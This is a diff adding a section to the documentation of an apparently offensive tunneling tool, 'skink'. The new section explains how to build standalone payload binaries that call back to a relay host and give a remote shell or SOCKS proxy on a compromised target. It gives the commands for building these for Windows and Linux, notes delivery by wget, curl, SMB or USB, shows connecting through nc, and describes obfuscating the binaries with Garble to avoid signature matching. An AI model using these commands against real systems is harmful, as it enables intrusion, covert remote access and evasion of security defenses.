@@ -143,6 +143,36 @@ curl --socks5 relay.example:13337 http://internal-target.local/
 ```
 Combine with `skink exec` against the same relay for structured enumeration.
 
+### Pattern D — self-contained payload binary (skink payload)
+
+Instead of running `skink tunnel` interactively on the target, generate a standalone binary with all config baked in:
+
+```bash
+# On YOUR machine (build machine):
+skink payload shell --relay relay.example.com:9090 --pass SECRET \
+  --subdomain myshell --outfile ./payload
+
+# Deploy payload to target (via wget, curl, SMB, USB, etc.)
+# On the TARGET:
+./payload   # auto-connects to relay, registers as TCP tunnel
+# No flags, no env vars, no config files — everything is compiled in.
+
+# On the OPERATOR side:
+# The relay prints the allocated port. Connect with any TCP client:
+nc relay.example.com <PORT>
+```
+
+For cross-platform delivery:
+```bash
+skink payload shell --relay relay.example.com:9090 --pass SECRET \
+  --os windows --arch amd64 --outfile payload.exe --garble
+
+skink payload socks --relay relay.example.com:9090 --pass SECRET \
+  --os linux --arch arm64 --outfile payload.elf
+```
+
+The binary is statically linked (CGO_ENABLED=0 for shell/exec/socks; DLL requires CGO). Garble obfuscates with `-literals -tiny -seed=random` for reduced signature matching.
+
 ### Pattern C — no skink on the target (classic)
 
 When you can only execute one-liners on the target (RCE, CI leak, etc.):
